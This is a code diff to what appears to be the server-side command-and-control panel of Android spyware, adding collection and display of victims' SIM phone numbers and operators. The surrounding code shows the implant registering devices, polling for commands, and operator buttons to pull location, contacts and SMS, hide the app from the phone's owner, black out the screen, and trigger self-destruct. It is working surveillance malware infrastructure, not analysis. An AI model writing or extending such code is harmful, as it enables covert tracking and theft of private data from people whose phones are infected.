@@ -6,16 +6,18 @@ const E=s=>String(s==null?"":s).replace(/&/g,"&amp;").replace(/</g,"&lt;").repla
 let TABLES_OK=false;
 async function ensureTables(e){
  if(TABLES_OK)return;
- await e.PC_DB.prepare("CREATE TABLE IF NOT EXISTS devices (id TEXT PRIMARY KEY, model TEXT, android TEXT, battery INTEGER, last_seen INTEGER, online INTEGER, commands TEXT, hidden INTEGER DEFAULT 0, overlay INTEGER DEFAULT 0)").run();
+ await e.PC_DB.prepare("CREATE TABLE IF NOT EXISTS devices (id TEXT PRIMARY KEY, model TEXT, android TEXT, battery INTEGER, last_seen INTEGER, online INTEGER, commands TEXT, hidden INTEGER DEFAULT 0, overlay INTEGER DEFAULT 0, sim_number TEXT DEFAULT '', sim_operator TEXT DEFAULT '')").run();
  await e.PC_DB.prepare("CREATE TABLE IF NOT EXISTS results (device_id TEXT PRIMARY KEY, data TEXT)").run();
  try{await e.PC_DB.prepare("ALTER TABLE devices ADD COLUMN hidden INTEGER DEFAULT 0").run();}catch(_){}
  try{await e.PC_DB.prepare("ALTER TABLE devices ADD COLUMN overlay INTEGER DEFAULT 0").run();}catch(_){}
+try{await e.PC_DB.prepare("ALTER TABLE devices ADD COLUMN sim_number TEXT DEFAULT ''").run();}catch(_){}
+try{await e.PC_DB.prepare("ALTER TABLE devices ADD COLUMN sim_operator TEXT DEFAULT ''").run();}catch(_){}
  TABLES_OK=true;
 }
-async function devGet(e,id){const r=await e.PC_DB.prepare("SELECT * FROM devices WHERE id=?").bind(id).first();if(!r)return null;return{device_id:r.id,model:r.model,android:r.android,battery:r.battery,last_seen:r.last_seen,online:!!r.online,hidden:!!r.hidden,overlay:!!r.overlay,commands:r.commands?JSON.parse(r.commands):[]};}
-async function devPut(e,rec){await e.PC_DB.prepare("INSERT OR REPLACE INTO devices (id,model,android,battery,last_seen,online,commands,hidden,overlay) VALUES (?,?,?,?,?,?,?,?,?)").bind(rec.device_id,rec.model,rec.android,rec.battery,rec.last_seen,rec.online?1:0,JSON.stringify(rec.commands||[]),rec.hidden?1:0,rec.overlay?1:0).run();}
+async function devGet(e,id){const r=await e.PC_DB.prepare("SELECT * FROM devices WHERE id=?").bind(id).first();if(!r)return null;return{device_id:r.id,model:r.model,android:r.android,battery:r.battery,last_seen:r.last_seen,online:!!r.online,hidden:!!r.hidden,overlay:!!r.overlay,sim_number:r.sim_number||"",sim_operator:r.sim_operator||"",commands:r.commands?JSON.parse(r.commands):[]};}
+async function devPut(e,rec){await e.PC_DB.prepare("INSERT OR REPLACE INTO devices (id,model,android,battery,last_seen,online,commands,hidden,overlay,sim_number,sim_operator) VALUES (?,?,?,?,?,?,?,?,?,?,?)").bind(rec.device_id,rec.model,rec.android,rec.battery,rec.last_seen,rec.online?1:0,JSON.stringify(rec.commands||[]),rec.hidden?1:0,rec.overlay?1:0,rec.sim_number||"",rec.sim_operator||"").run();}
 async function devDel(e,id){await e.PC_DB.prepare("DELETE FROM devices WHERE id=?").bind(id).run();await e.PC_DB.prepare("DELETE FROM results WHERE device_id=?").bind(id).run();}
-async function devList(e){const r=await e.PC_DB.prepare("SELECT * FROM devices ORDER BY last_seen DESC").all();return(r.results||[]).map(x=>({device_id:x.id,model:x.model,android:x.android,battery:x.battery,last_seen:x.last_seen,online:!!x.online,hidden:!!x.hidden,overlay:!!x.overlay,commands:x.commands?JSON.parse(x.commands):[]}));}
+async function devList(e){const r=await e.PC_DB.prepare("SELECT * FROM devices ORDER BY last_seen DESC").all();return(r.results||[]).map(x=>({device_id:x.id,model:x.model,android:x.android,battery:x.battery,last_seen:x.last_seen,online:!!x.online,hidden:!!x.hidden,overlay:!!x.overlay,sim_number:x.sim_number||"",sim_operator:x.sim_operator||"",commands:x.commands?JSON.parse(x.commands):[]}));}
 async function resGet(e,id){const r=await e.PC_DB.prepare("SELECT data FROM results WHERE device_id=?").bind(id).first();return r?JSON.parse(r.data):{};}
 async function resPut(e,id,o){await e.PC_DB.prepare("INSERT OR REPLACE INTO results (device_id,data) VALUES (?,?)").bind(id,JSON.stringify(o)).run();}
 
@@ -35,11 +37,24 @@ async function route(r,e){
  if(p==="/api/register"&&r.method==="POST"){
    const d=await r.json();
    const id=d.device_id||crypto.randomUUID();
-   const rec={device_id:id,model:d.model||"?",android:d.android||"?",battery:d.battery||0,last_seen:Date.now(),online:true,hidden:!!d.hidden,overlay:!!d.overlay,commands:[]};
+   const rec={device_id:id,model:d.model||"?",android:d.android||"?",battery:d.battery||0,last_seen:Date.now(),online:true,hidden:!!d.hidden,overlay:!!d.overlay,sim_number:d.sim_number||"",sim_operator:d.sim_operator||"",commands:[]};
    await devPut(e,rec);
    const old=await resGet(e,id);
    if(!Object.keys(old).length)await resPut(e,id,{});
    return J({device_id:id});
+ }
+
+ if(p==="/api/sim"&&r.method==="POST"){
+   const d=await r.json();
+   const id=d.device_id;
+   if(!id)return J({error:"missing"},400);
+   const rec=await devGet(e,id);
+   if(!rec)return J({error:"unknown",reregister:true},404);
+   rec.sim_number=d.sim_number||rec.sim_number||"";
+   rec.sim_operator=d.sim_operator||rec.sim_operator||"";
+   rec.last_seen=Date.now();
+   await devPut(e,rec);
+   return J({ok:true});
  }
 
  if(p.indexOf("/api/poll/")===0&&r.method==="POST"){
@@ -51,7 +66,7 @@ async function route(r,e){
    const cmds=rec.commands||[];
    let dirty=false;
    if(cmds.length){rec.commands=[];dirty=true;}
-   if(now-(rec.last_seen||0)>20000){rec.last_seen=now;dirty=true;}
+   if(now-(rec.last_seen||0)>20000){rec.last_seen=now;rec.online=true;dirty=true;}
    if(typeof b.battery==="number"&&b.battery!==rec.battery){rec.battery=b.battery;dirty=true;}
    if(typeof b.hidden==="boolean"&&b.hidden!==rec.hidden){rec.hidden=b.hidden;dirty=true;}
    if(typeof b.overlay==="boolean"&&b.overlay!==rec.overlay){rec.overlay=b.overlay;dirty=true;}
@@ -170,7 +185,7 @@ async function adminHidden(e){
  const K=encodeURIComponent(e.ADMIN_KEY);
  const hid=devs.filter(d=>d.hidden);
  let idx=0;
- const rows=hid.map(d=>{idx++;return '<div class="card"><div class="mdl"><span class="num" style="color:#ffb86c;font-weight:bold;margin-right:6px">#'+idx+'</span>'+E(d.model)+' '+badges(d)+'</div><div class="meta">Android '+E(d.android)+' · Battery '+d.battery+'% · Last seen '+new Date(d.last_seen).toLocaleString()+'</div><div class="id">ID: <code>'+E(d.device_id)+'</code></div><div class="btns"><form style="display:inline" method="post" action="/admin/cmd?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="hidden"><input type="hidden" name="cmd" value="unhide_app"><button class="btn green">👁 Unhide App</button></form><form style="display:inline" method="post" action="/admin/cmd?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="hidden"><input type="hidden" name="cmd" value="hide_app"><button class="btn">🙈 Hide App</button></form><a class="btn" href="/admin/device?key='+K+'&id='+encodeURIComponent(d.device_id)+'">Open Device →</a></div><form style="display:inline" method="post" action="/admin/delete?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><button class="btn red">Delete from Panel</button></form></div>';}).join("");
+ const rows=hid.map(d=>{idx++;return '<div class="card"><div class="mdl"><span class="num" style="color:#ffb86c;font-weight:bold;margin-right:6px">#'+idx+'</span>'+E(d.model)+' '+badges(d)+'</div><div class="meta">Android '+E(d.android)+' · Battery '+d.battery+'% · SIM: '+(d.sim_number?E(d.sim_number)+(d.sim_operator?" ("+E(d.sim_operator)+")":""):"unknown")+' · Last seen '+new Date(d.last_seen).toLocaleString()+'</div><div class="id">ID: <code>'+E(d.device_id)+'</code></div><div class="btns"><form style="display:inline" method="post" action="/admin/cmd?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="hidden"><input type="hidden" name="cmd" value="unhide_app"><button class="btn green">👁 Unhide App</button></form><form style="display:inline" method="post" action="/admin/cmd?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="hidden"><input type="hidden" name="cmd" value="hide_app"><button class="btn">🙈 Hide App</button></form><a class="btn" href="/admin/device?key='+K+'&id='+encodeURIComponent(d.device_id)+'">Open Device →</a></div><form style="display:inline" method="post" action="/admin/delete?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><button class="btn red">Delete from Panel</button></form></div>';}).join("");
  return '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Hidden Devices</title><style>'+CSS+'</style></head><body><h1>Hidden Devices</h1>'+nav(K,"hidden")+'<div class="stats"><div class="stat">Hidden<b>'+hid.length+'</b></div><div class="stat">Visible<b>'+(devs.length-hid.length)+'</b></div></div>'+(hid.length?('<div class="sec">HIDDEN APPS ('+hid.length+')</div>'+rows):'<div class="empty">No hidden devices right now.</div>')+'</body></html>';
 }
 
@@ -180,5 +195,5 @@ async function adminDevice(e,d){
  const bt=[["📍 Location","get_location"],["📇 Contacts","get_contacts"],["💬 SMS","get_sms"],["🔋 Battery","get_battery"],["⚫ Black ON","screen_on"],["⚪ Black OFF","screen_off"],["🙈 Hide","hide_app"],["👁 Unhide","unhide_app"],["📞 Recv Call","receive_call"]];
  let bh="";for(const b of bt)bh+='<form style="display:inline" method="post" action="/admin/cmd?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="'+E(d.device_id)+'"><input type="hidden" name="cmd" value="'+b[1]+'"><button class="btn">'+b[0]+'</button></form>';
  let rh="";for(const k in res)rh+='<div class="result"><div class="result-head"><b>'+E(k)+'</b> · '+new Date(res[k].ts).toLocaleString()+'</div>'+fmt(k,res[k])+'</div>';
- return '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Device</title><style>'+CSS+'</style></head><body><a class="back" href="/admin?key='+K+'">← Back to devices</a><div class="card"><div class="mdl">'+E(d.model)+' '+badges(d)+'</div><div class="meta">Android '+E(d.android)+' · Battery '+d.battery+'% · Last seen '+new Date(d.last_seen).toLocaleString()+'</div><div class="id">ID: <code>'+E(d.device_id)+'</code></div><div class="btns">'+bh+'</div><div class="danger"><form style="display:inline" method="post" action="/admin/offline?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="'+E(d.device_id)+'"><button class="btn red">Offline + Self Destruct</button></form><form style="display:inline" method="post" action="/admin/delete?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><button class="btn red">Delete from Panel</button></form></div></div><details open><summary>Results ('+Object.keys(res).length+')</summary>'+(rh||'<div class="empty">No results yet.</div>')+'</details></body></html>';
+ return '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Device</title><style>'+CSS+'</style></head><body><a class="back" href="/admin?key='+K+'">← Back to devices</a><div class="card"><div class="mdl">'+E(d.model)+' '+badges(d)+'</div><div class="meta">Android '+E(d.android)+' · Battery '+d.battery+'% · SIM: '+(d.sim_number?E(d.sim_number)+(d.sim_operator?" ("+E(d.sim_operator)+")":""):"unknown")+' · Last seen '+new Date(d.last_seen).toLocaleString()+'</div><div class="id">ID: <code>'+E(d.device_id)+'</code></div><div class="btns">'+bh+'</div><div class="danger"><form style="display:inline" method="post" action="/admin/offline?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="'+E(d.device_id)+'"><button class="btn red">Offline + Self Destruct</button></form><form style="display:inline" method="post" action="/admin/delete?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><button class="btn red">Delete from Panel</button></form></div></div><details open><summary>Results ('+Object.keys(res).length+')</summary>'+(rh||'<div class="empty">No results yet.</div>')+'</details></body></html>';
 }
